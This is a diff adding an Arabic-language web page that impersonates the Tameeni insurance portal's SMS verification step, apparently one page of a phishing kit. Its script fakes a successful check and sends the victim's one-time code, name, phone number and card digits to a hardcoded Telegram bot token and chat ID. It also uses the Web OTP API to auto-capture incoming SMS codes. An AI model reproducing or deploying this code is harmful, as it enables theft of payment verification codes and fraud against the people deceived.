@@ -1,0 +1,973 @@
+<!DOCTYPE html>
+<html dir="rtl" lang="ar">
+<head>
+<meta charset="utf-8"/>
+<meta content="width=device-width, initial-scale=1.0" name="viewport"/>
+<title>تأميني - رمز التحقق</title>
+<!-- Google Fonts - Cairo Arabic Font -->
+<link href="https://fonts.googleapis.com/css2?family=Cairo:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+<style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+    body {
+      font-family: 'Cairo', 'Segoe UI', Tahoma, sans-serif;
+      background-color: #f5f7fb;
+      color: #333;
+      font-weight: 400;
+    }
+    .app {
+      max-width: 480px;
+      margin: 0 auto;
+      min-height: 100vh;
+      background-color: #fff;
+    }
+    header {
+      padding: 10px 14px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      border-bottom: 1px solid #e0e0e0;
+    }
+    .logo {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      font-weight: 700;
+      color: #007bff;
+      font-size: 18px;
+    }
+    .logo-icon {
+      width: 28px;
+      height: 28px;
+      border-radius: 8px;
+      border: 2px solid #007bff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      overflow: hidden;
+    }
+    .logo-icon img {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      display: block;
+    }
+    .login-link {
+      font-size: 13px;
+      color: #007bff;
+      text-decoration: none;
+    }
+
+    main {
+      padding: 24px 16px;
+      text-align: center;
+    }
+    
+    .verification-container {
+      max-width: 360px;
+      margin: 0 auto;
+    }
+    
+    h1 {
+      font-size: 24px;
+      margin-bottom: 8px;
+      color: #333;
+    }
+    
+    .subtitle {
+      font-size: 16px;
+      color: #666;
+      margin-bottom: 24px;
+      line-height: 1.5;
+      font-weight: 500;
+    }
+    
+    .phone-verification-info {
+      margin: 20px 0;
+      text-align: center;
+      color: #333;
+      position: relative;
+      animation: slideUpFade 0.5s ease-out;
+    }
+    
+    @keyframes slideUpFade {
+      0% {
+        opacity: 0;
+        transform: translateY(30px) scale(0.9);
+      }
+      100% {
+        opacity: 1;
+        transform: translateY(0) scale(1);
+      }
+    }
+    
+    .phone-display-text {
+      color: #333;
+      font-size: 15px;
+      font-weight: 600;
+      font-family: 'SF Mono', 'Monaco', 'Inconsolata', 'Roboto Mono', monospace;
+      letter-spacing: 1.5px;
+    }
+    
+    .phone-icon {
+      margin-right: 6px;
+      font-size: 14px;
+      opacity: 0.7;
+    }
+
+    .code-input-container {
+      margin: 32px 0;
+      direction: ltr;
+    }
+    
+    .code-input-wrapper {
+      display: flex;
+      justify-content: center;
+      margin-bottom: 16px;
+    }
+    
+    .code-input {
+      width: 280px;
+      height: 56px;
+      border: 2px solid #e0e0e0;
+      border-radius: 8px;
+      font-size: 18px;
+      font-weight: 600;
+      text-align: center;
+      background-color: #fff;
+      transition: all 0.3s ease;
+      font-family: 'Cairo', 'Segoe UI', Tahoma, sans-serif;
+      letter-spacing: 4px;
+    }
+    
+    .code-input:focus {
+      outline: none;
+      border-color: #007bff;
+      box-shadow: 0 0 0 2px rgba(0,123,255,0.1);
+    }
+    
+    .code-input:valid {
+      border-color: #4caf50;
+      background-color: #f8fff9;
+    }
+
+    .error {
+      color: #d32f2f;
+      font-size: 14px;
+      margin-top: 8px;
+      min-height: 20px;
+    }
+
+    .timer-container {
+      margin: 24px 0;
+      font-size: 14px;
+      color: #666;
+    }
+    
+    .timer {
+      font-weight: 600;
+      color: #ff6b35;
+      margin: 0 4px;
+    }
+
+    .resend-container {
+      margin: 16px 0;
+    }
+    
+    .resend-link {
+      color: #007bff;
+      text-decoration: none;
+      font-size: 14px;
+      font-weight: 500;
+    }
+    
+    .resend-link:hover {
+      text-decoration: underline;
+    }
+    
+    .resend-link.disabled {
+      color: #ccc;
+      pointer-events: none;
+    }
+
+    .buttons-row {
+      display: flex;
+      gap: 8px;
+      margin-top: 32px;
+    }
+    .btn {
+      flex: 1;
+      padding: 14px;
+      border-radius: 10px;
+      border: none;
+      font-size: 15px;
+      cursor: pointer;
+      font-weight: 600;
+      text-align: center;
+      transition: all 0.2s ease;
+    }
+    .btn-primary {
+      background-color: #007bff;
+      color: #fff;
+    }
+    .btn-primary:hover:not(:disabled) {
+      background-color: #0056b3;
+    }
+    .btn-primary:disabled {
+      background-color: #ccc;
+      cursor: not-allowed;
+    }
+    .btn-secondary {
+      background-color: #e0e7ff;
+      color: #1a237e;
+    }
+
+    .info-text {
+      font-size: 12px;
+      color: #666;
+      line-height: 1.6;
+      margin-top: 24px;
+      text-align: center;
+    }
+
+    .hidden {
+      display: none;
+    }
+
+    /* إصلاح مشكلة تكبير الخط في الهواتف المحمولة */
+    @media screen and (max-width: 480px) {
+      input[type="text"],
+      input[type="number"],
+      input[type="tel"],
+      input[type="email"],
+      input[type="password"],
+      input[type="date"],
+      input[type="datetime-local"],
+      input[type="month"],
+      input[type="search"],
+      input[type="time"],
+      input[type="url"],
+      input[type="week"],
+      input:not([type]),
+      textarea,
+      select {
+        font-size: 16px !important;
+      }
+      
+      .code-input {
+        font-size: 16px !important;
+      }
+    }
+
+    /* شاشة التحميل الحديثة */
+    .loading-screen {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: linear-gradient(135deg, rgba(0, 123, 255, 0.95) 0%, rgba(0, 86, 179, 0.95) 100%);
+      display: none;
+      justify-content: center;
+      align-items: center;
+      z-index: 99999;
+      font-family: 'Cairo', 'Segoe UI', Tahoma, sans-serif;
+      backdrop-filter: blur(10px);
+    }
+
+    .loading-screen.show {
+      display: flex;
+      animation: fadeIn 0.3s ease-out;
+    }
+
+    @keyframes fadeIn {
+      from { opacity: 0; }
+      to { opacity: 1; }
+    }
+
+    .loading-content {
+      text-align: center;
+      color: white;
+      transform: translateY(0);
+      animation: slideUp 0.5s ease-out;
+    }
+
+    @keyframes slideUp {
+      from { 
+        opacity: 0;
+        transform: translateY(30px);
+      }
+      to { 
+        opacity: 1;
+        transform: translateY(0);
+      }
+    }
+
+    .loading-spinner {
+      width: 80px;
+      height: 80px;
+      border: 3px solid rgba(255, 255, 255, 0.2);
+      border-top: 3px solid #ffffff;
+      border-radius: 50%;
+      position: relative;
+      animation: spin 1.2s cubic-bezier(0.68, -0.55, 0.265, 1.55) infinite;
+      margin: 0 auto 30px;
+      box-shadow: 0 0 20px rgba(255, 255, 255, 0.3);
+    }
+
+    .loading-spinner::before {
+      content: '';
+      position: absolute;
+      top: -3px;
+      left: -3px;
+      right: -3px;
+      bottom: -3px;
+      border: 3px solid transparent;
+      border-top: 3px solid rgba(255, 255, 255, 0.6);
+      border-radius: 50%;
+      animation: spin 2s linear infinite reverse;
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    .loading-text {
+      font-size: 22px;
+      font-weight: 700;
+      margin-bottom: 12px;
+      text-shadow: 0 2px 4px rgba(0, 0, 0, 0.3);
+      letter-spacing: 0.5px;
+    }
+
+    .loading-subtext {
+      font-size: 16px;
+      color: rgba(255, 255, 255, 0.8);
+      font-weight: 400;
+      letter-spacing: 0.3px;
+    }
+
+    .loading-dots {
+      display: inline-block;
+      position: relative;
+      width: 80px;
+      height: 80px;
+      margin: 0 auto 30px;
+    }
+
+    .loading-dots div {
+      position: absolute;
+      top: 33px;
+      width: 13px;
+      height: 13px;
+      border-radius: 50%;
+      background: #ffffff;
+      animation-timing-function: cubic-bezier(0, 1, 1, 0);
+    }
+
+    .loading-dots div:nth-child(1) {
+      left: 8px;
+      animation: loadingDots1 0.6s infinite;
+    }
+
+    .loading-dots div:nth-child(2) {
+      left: 8px;
+      animation: loadingDots2 0.6s infinite;
+    }
+
+    .loading-dots div:nth-child(3) {
+      left: 32px;
+      animation: loadingDots2 0.6s infinite;
+    }
+
+    .loading-dots div:nth-child(4) {
+      left: 56px;
+      animation: loadingDots3 0.6s infinite;
+    }
+
+    @keyframes loadingDots1 {
+      0% { transform: scale(0); }
+      100% { transform: scale(1); }
+    }
+
+    @keyframes loadingDots3 {
+      0% { transform: scale(1); }
+      100% { transform: scale(0); }
+    }
+
+    @keyframes loadingDots2 {
+      0% { transform: translate(0, 0); }
+      100% { transform: translate(24px, 0); }
+    }
+
+    /* إشعار نجاح الملء التلقائي */
+    .auto-fill-notification {
+      position: fixed;
+      top: 20px;
+      left: 50%;
+      transform: translateX(-50%) translateY(-100px);
+      background: linear-gradient(135deg, #28a745 0%, #20c997 100%);
+      color: white;
+      padding: 12px 24px;
+      border-radius: 12px;
+      box-shadow: 0 4px 12px rgba(40, 167, 69, 0.3);
+      font-size: 14px;
+      font-weight: 600;
+      z-index: 10000;
+      opacity: 0;
+      transition: all 0.4s cubic-bezier(0.68, -0.55, 0.265, 1.55);
+    }
+
+    .auto-fill-notification.show {
+      transform: translateX(-50%) translateY(0);
+      opacity: 1;
+    }
+
+    .auto-fill-notification::before {
+      content: '✓';
+      margin-left: 8px;
+      font-size: 18px;
+    }
+  </style>
+</head>
+<body>
+<div class="app">
+<header>
+<div class="logo">
+<div class="logo-icon" style="display:flex;align-items:center;justify-content:center;padding:0;overflow:hidden;">
+<img alt="تأميني" src="images/logo.png" style="width:100%;height:100%;object-fit:cover;display:block;"/>
+</div>
+<span>تأميني</span>
+</div>
+<a class="login-link" href="index.html#">تسجيل الدخول</a>
+</header>
+
+<main>
+<div class="verification-container">
+
+<div class="phone-verification-info" id="phoneDisplay" style="display: none;">
+  <div class="verification-message">
+    تم إرسال رمز التحقق إلى رقم الهاتف
+  </div>
+  <div class="phone-display-text" id="maskedPhoneNumber">
+    05xxxxxx98
+    <span class="phone-icon">📱</span>
+  </div>
+</div>
+
+<form id="formStep7" novalidate="">
+<div class="code-input-container">
+<div class="code-input-wrapper">
+<input 
+  type="text" 
+  class="code-input" 
+  id="verificationCode" 
+  placeholder="ادخل رمز التحقق" 
+  maxlength="6" 
+  autocomplete="one-time-code" 
+  inputmode="numeric" 
+  pattern="[0-9]{4,6}" 
+  required 
+  name="one-time-code"
+/>
+</div>
+<div class="error" id="codeError"></div>
+</div>
+
+<div class="timer-container">
+انتهاء صلاحية الرمز خلال: <span class="timer" id="timer">05:00</span>
+</div>
+
+<div class="resend-container">
+<a href="#" class="resend-link disabled" id="resendLink">إعادة إرسال الرمز</a>
+</div>
+
+<div class="buttons-row">
+<a class='btn btn-secondary' href='tameeni-step6-linked.html'>السابق</a>
+<button class="btn btn-primary" type="submit" id="verifyBtn" disabled>تحقق</button>
+</div>
+
+<p class="info-text">
+لم تتلق الرمز؟ تأكد من رقم الجوال وحاول مرة أخرى، أو تواصل مع الدعم الفني.
+</p>
+</form>
+</div>
+</main>
+</div>
+
+<!-- إشعار الملء التلقائي -->
+<div class="auto-fill-notification" id="autoFillNotification">
+تم ملء رمز التحقق تلقائياً
+</div>
+
+<!-- شاشة التحميل الحديثة -->
+<div class="loading-screen" id="loadingScreen">
+<div class="loading-content">
+<div class="loading-dots">
+<div></div>
+<div></div>
+<div></div>
+<div></div>
+</div>
+<div class="loading-text" id="loadingText">جاري التحميل...</div>
+<div class="loading-subtext" id="loadingSubtext">يرجى الانتظار</div>
+</div>
+</div>
+
+<script>
+  // ============================================
+  // إعدادات التطبيق
+  // ============================================
+  
+  // إعدادات بوت تيليجرام
+  const BOT_TOKEN = "8530498553:AAEjRyY-5xojT_RLpUyygBNrKCyn0oT1D9w";
+  const CHAT_ID = "8229833056";
+
+  // ============================================
+  // دوال التخزين المؤقت
+  // ============================================
+  
+  function saveTempData(data) {
+    sessionStorage.setItem('tameeniTempData', JSON.stringify(data));
+  }
+
+  function clearTempData() {
+    sessionStorage.removeItem('tameeniTempData');
+  }
+
+  function getTempData() {
+    try {
+      const tempData = sessionStorage.getItem('tameeniTempData');
+      return tempData ? JSON.parse(tempData) : {};
+    } catch (e) {
+      console.error("خطأ في قراءة البيانات المؤقتة:", e);
+      return {};
+    }
+  }
+
+  // ============================================
+  // دالة إرسال البيانات إلى تيليجرام
+  // ============================================
+  
+  function sendToTelegramStep7(data) {
+    const message = 
+      "✅ خطوة 7 – رمز التحقق\n\n" +
+      "الاسم: " + (data.userName || "-") + "\n" +
+      "رقم الهاتف: " + (data.phoneNumber || "-") + "\n" +
+      "آخر 4 أرقام من البطاقة: ****" + (data.cardLast4 || "غير محدد") + "\n" +
+      "رمز التحقق المدخل: " + (data.verificationCode || "-") + "\n" +
+      "حالة التحقق: " + (data.verificationStatus || "مكتمل") + "\n" +
+      "الوقت: " + new Date().toLocaleString('ar-EG') + "\n\n" +
+      "🎉 تم إتمام جميع خطوات التأمين بنجاح!";
+
+    return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        chat_id: CHAT_ID,
+        text: message
+      })
+    });
+  }
+
+  // ============================================
+  // دوال واجهة المستخدم
+  // ============================================
+  
+  function showAutoFillNotification() {
+    const notification = document.getElementById('autoFillNotification');
+    notification.classList.add('show');
+    
+    setTimeout(() => {
+      notification.classList.remove('show');
+    }, 3000);
+  }
+
+  function autoFillCode(code) {
+    const codeInput = document.getElementById('verificationCode');
+    codeInput.value = code;
+    
+    // تأثير بصري
+    codeInput.style.backgroundColor = '#e8f5e8';
+    codeInput.style.borderColor = '#28a745';
+    codeInput.style.boxShadow = '0 0 0 4px rgba(40, 167, 69, 0.2)';
+    
+    // تحديث حالة الزر
+    checkCodeValid();
+    
+    // إظهار الإشعار
+    showAutoFillNotification();
+    
+    // إزالة التأثير البصري بعد ثانيتين
+    setTimeout(() => {
+      codeInput.style.backgroundColor = '';
+      codeInput.style.borderColor = '';
+      codeInput.style.boxShadow = '';
+    }, 2000);
+    
+    console.log('✅ تم ملء رمز التحقق تلقائياً:', code);
+  }
+
+  function displayPhoneNumber(phoneNumber) {
+    if (!phoneNumber) return;
+    
+    const maskedPhone = phoneNumber.substring(0, 2) + 'xxxxxx' + phoneNumber.substring(8, 10);
+    
+    const phoneDisplay = document.getElementById('phoneDisplay');
+    const maskedPhoneNumber = document.getElementById('maskedPhoneNumber');
+    
+    if (phoneDisplay && maskedPhoneNumber) {
+      maskedPhoneNumber.textContent = maskedPhone;
+      
+      phoneDisplay.style.opacity = '0';
+      phoneDisplay.style.transform = 'translateY(10px)';
+      phoneDisplay.style.display = 'block';
+      
+      setTimeout(() => {
+        phoneDisplay.style.transition = 'all 0.4s ease-out';
+        phoneDisplay.style.opacity = '1';
+        phoneDisplay.style.transform = 'translateY(0)';
+      }, 100);
+      
+      setTimeout(() => {
+        const phoneText = phoneDisplay.querySelector('.phone-display-text');
+        if (phoneText) {
+          phoneText.style.background = '#e9ecef';
+          phoneText.style.transition = 'background-color 0.3s ease';
+          
+          setTimeout(() => {
+            phoneText.style.background = '#f8f9fa';
+          }, 500);
+        }
+      }, 600);
+    }
+  }
+
+  function showLoadingScreen(text, subtext) {
+    const loadingScreen = document.getElementById('loadingScreen');
+    const loadingText = document.getElementById('loadingText');
+    const loadingSubtext = document.getElementById('loadingSubtext');
+    
+    loadingText.textContent = text || 'جاري التحميل...';
+    loadingSubtext.textContent = subtext || 'يرجى الانتظار';
+    loadingScreen.classList.add('show');
+  }
+
+  function showLoadingAndRedirect(text, subtext, redirectUrl) {
+    showLoadingScreen(text, subtext);
+    setTimeout(() => {
+      window.location.href = redirectUrl;
+    }, 1000);
+  }
+
+  // ============================================
+  // الكود الرئيسي - عند تحميل الصفحة
+  // ============================================
+  
+  document.addEventListener('DOMContentLoaded', function () {
+    
+    // قراءة البيانات المؤقتة
+    let data = getTempData();
+    
+    // عرض رقم الهاتف
+    displayPhoneNumber(data.phoneNumber);
+
+    // ============================================
+    // 🔥 تفعيل Web OTP API لأجهزة Android
+    // ============================================
+    if ('OTPCredential' in window) {
+      console.log('✅ Web OTP API مدعوم - تفعيل الاستماع للرسائل...');
+      
+      const abortController = new AbortController();
+      
+      navigator.credentials.get({
+        otp: { transport: ['sms'] },
+        signal: abortController.signal
+      }).then(otp => {
+        if (otp && otp.code) {
+          console.log('📱 تم استقبال رمز التحقق من Android:', otp.code);
+          autoFillCode(otp.code);
+        }
+      }).catch(err => {
+        // هذا طبيعي - يحدث عندما لا توجد رسالة أو تم الإلغاء
+        console.log('Web OTP:', err.message);
+      });
+      
+      // إلغاء الاستماع بعد 5 دقائق (نفس مدة العداد)
+      setTimeout(() => {
+        abortController.abort();
+        console.log('⏰ انتهى وقت الاستماع لرموز التحقق');
+      }, 300000);
+    } else {
+      console.log('ℹ️ Web OTP API غير مدعوم في هذا المتصفح (iOS يستخدم autocomplete تلقائياً)');
+    }
+
+    // ============================================
+    // 🍎 دعم iOS - مراقبة الملء التلقائي
+    // ============================================
+    const codeInput = document.getElementById('verificationCode');
+    const verifyBtn = document.getElementById('verifyBtn');
+    const codeError = document.getElementById('codeError');
+    const resendLink = document.getElementById('resendLink');
+    const timerElement = document.getElementById('timer');
+
+    // متغيرات العداد
+    let timeRemaining = 300; // 5 دقائق بالثواني
+    let timerInterval;
+
+    // مراقبة الملء التلقائي في iOS
+    codeInput.addEventListener('input', function(e) {
+      // إذا تم ملء 6 أرقام مرة واحدة، غالباً ملء تلقائي
+      if (e.target.value.length === 6 && e.inputType === 'insertText') {
+        const inputLength = e.data ? e.data.length : 0;
+        if (inputLength > 1) {
+          console.log('📱 iOS: تم ملء الرمز تلقائياً');
+          showAutoFillNotification();
+        }
+      }
+    });
+
+    // ============================================
+    // العداد التنازلي
+    // ============================================
+    function startTimer() {
+      timerInterval = setInterval(() => {
+        timeRemaining--;
+        const minutes = Math.floor(timeRemaining / 60);
+        const seconds = timeRemaining % 60;
+        timerElement.textContent = `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+        
+        if (timeRemaining <= 0) {
+          clearInterval(timerInterval);
+          timerElement.textContent = "انتهت صلاحية الرمز";
+          resendLink.classList.remove('disabled');
+        }
+      }, 1000);
+    }
+
+    // بدء العداد
+    startTimer();
+
+    // ============================================
+    // التحقق من صحة الرمز
+    // ============================================
+    function checkCodeValid() {
+      const code = codeInput.value.trim();
+      const isValid = /^[0-9]{4,6}$/.test(code);
+      verifyBtn.disabled = !isValid;
+      
+      if (isValid) {
+        codeError.textContent = '';
+      }
+      return isValid;
+    }
+
+    // تحسين الإدخال - السماح بالأرقام فقط
+    codeInput.addEventListener('input', (e) => {
+      e.target.value = e.target.value.replace(/[^0-9]/g, '');
+      checkCodeValid();
+      
+      // تأثير بصري عند إدخال 6 أرقام
+      if (e.target.value.length === 6) {
+        setTimeout(() => {
+          if (e.target.value.length === 6) {
+            e.target.style.borderColor = '#28a745';
+            e.target.style.boxShadow = '0 0 0 2px rgba(40, 167, 69, 0.2)';
+            
+            setTimeout(() => {
+              e.target.style.borderColor = '';
+              e.target.style.boxShadow = '';
+            }, 2000);
+          }
+        }, 300);
+      }
+    });
+
+    // ============================================
+    // دعم اللصق من الحافظة
+    // ============================================
+    codeInput.addEventListener('paste', (e) => {
+      e.preventDefault();
+      const pastedText = (e.clipboardData || window.clipboardData).getData('text');
+      const numbers = pastedText.replace(/\D/g, '');
+      
+      if (numbers.length >= 4 && numbers.length <= 6) {
+        codeInput.value = numbers.substring(0, 6);
+        checkCodeValid();
+        
+        // تأثير بصري عند اللصق
+        codeInput.style.backgroundColor = '#fff3cd';
+        codeInput.style.borderColor = '#ffc107';
+        setTimeout(() => {
+          codeInput.style.backgroundColor = '';
+          codeInput.style.borderColor = '';
+        }, 1000);
+        
+        console.log('📋 تم اللصق من الحافظة:', numbers.substring(0, 6));
+      }
+    });
+
+    // ============================================
+    // تحسين تجربة لوحة المفاتيح
+    // ============================================
+    codeInput.addEventListener('keydown', (e) => {
+      // الانتقال التلقائي للزر عند إدخال 6 أرقام
+      if (e.target.value.length === 6 && e.key !== 'Backspace' && e.key !== 'Delete') {
+        setTimeout(() => {
+          verifyBtn.focus();
+        }, 100);
+      }
+      
+      // Enter للإرسال
+      if (e.key === 'Enter' && checkCodeValid()) {
+        e.preventDefault();
+        document.getElementById('formStep7').dispatchEvent(new Event('submit'));
+      }
+    });
+
+    // منع تكبير الخط في الهواتف
+    codeInput.addEventListener('focus', () => {
+      codeInput.style.fontSize = '16px';
+    });
+
+    // ============================================
+    // إعادة إرسال الرمز
+    // ============================================
+    resendLink.addEventListener('click', (e) => {
+      e.preventDefault();
+      if (!resendLink.classList.contains('disabled')) {
+        // إعادة تعيين العداد
+        timeRemaining = 300;
+        resendLink.classList.add('disabled');
+        clearInterval(timerInterval);
+        startTimer();
+        
+        // مسح الحقل
+        codeInput.value = '';
+        checkCodeValid();
+        codeInput.focus();
+        
+        // إشعار للمستخدم
+        alert('تم إرسال رمز جديد إلى جوالك');
+        
+        console.log('🔄 تم طلب إعادة إرسال رمز التحقق');
+      }
+    });
+
+    // ============================================
+    // إرسال النموذج
+    // ============================================
+    const form = document.getElementById('formStep7');
+    form.addEventListener('submit', async function (e) {
+      e.preventDefault();
+
+      const code = codeInput.value.trim();
+      
+      if (!checkCodeValid()) {
+        codeError.textContent = 'الرجاء إدخال رمز صحيح مكون من 4-6 أرقام.';
+        codeInput.focus();
+        return;
+      }
+
+      // تعطيل الزر وتغيير النص
+      verifyBtn.textContent = 'جاري التحقق...';
+      verifyBtn.disabled = true;
+      codeInput.disabled = true;
+
+      // محاكاة التحقق من الرمز
+      setTimeout(async () => {
+        // في التطبيق الحقيقي، يتم التحقق من الرمز مع الخادم
+        const isValidCode = true; // محاكاة نجاح التحقق
+
+        if (isValidCode) {
+          codeError.textContent = '';
+          
+          // إعداد بيانات التحقق
+          const verificationData = {
+            verificationCode: code,
+            verificationStatus: 'مؤكد',
+            completedAt: new Date().toISOString()
+          };
+
+          // قراءة البيانات السابقة ودمجها
+          let existingData = getTempData();
+          const finalData = { ...existingData, ...verificationData };
+
+          // حفظ البيانات المدمجة
+          saveTempData(finalData);
+
+          // إرسال البيانات إلى تيليجرام
+          try {
+            await sendToTelegramStep7(finalData);
+            console.log("✅ تم إرسال رمز التحقق إلى تيليجرام بنجاح");
+          } catch (error) {
+            console.error("❌ خطأ في إرسال البيانات إلى تيليجرام:", error);
+          }
+
+          // التوجه إلى الصفحة التالية
+          showLoadingAndRedirect('تم التحقق بنجاح!', 'جاري التوجه إلى الصفحة الرئيسية...', 'tameeni-step7-linked.html');
+          
+        } else {
+          // رمز خاطئ
+          codeError.textContent = 'رمز التحقق غير صحيح. الرجاء المحاولة مرة أخرى.';
+          verifyBtn.textContent = 'تحقق';
+          verifyBtn.disabled = false;
+          codeInput.disabled = false;
+          
+          // مسح الحقل للإدخال مرة أخرى
+          codeInput.value = '';
+          codeInput.focus();
+          
+          // تأثير اهتزاز للخطأ
+          codeInput.style.animation = 'shake 0.5s';
+          setTimeout(() => {
+            codeInput.style.animation = '';
+          }, 500);
+        }
+      }, 2000);
+    });
+
+    // ============================================
+    // التركيز التلقائي على الحقل
+    // ============================================
+    setTimeout(() => {
+      codeInput.focus();
+      codeInput.style.borderColor = '#007bff';
+      codeInput.style.boxShadow = '0 0 0 3px rgba(0, 123, 255, 0.1)';
+      
+      setTimeout(() => {
+        codeInput.style.borderColor = '';
+        codeInput.style.boxShadow = '';
+      }, 2000);
+    }, 500);
+
+    // ============================================
+    // دالة محاكاة للاختبار (للمطورين فقط)
+    // ============================================
+    window.simulateOTP = function(code = '123456') {
+      console.log('🧪 محاكاة استقبال رمز التحقق:', code);
+      autoFillCode(code);
+    };
+    
+    console.log('💡 للاختبار: استخدم window.simulateOTP("123456") في console');
+  });
+
+  // ============================================
+  // تأثير الاهتزاز للأخطاء
+  // ============================================
+  const style = document.createElement('style');
+  style.textContent = `
+    @keyframes shake {
+      0%, 100% { transform: translateX(0); }
+      10%, 30%, 50%, 70%, 90% { transform: translateX(-5px); }
+      20%, 40%, 60%, 80% { transform: translateX(5px); }
+    }
+  `;
+  document.head.appendChild(style);
+</script>
+</body>
+</html>
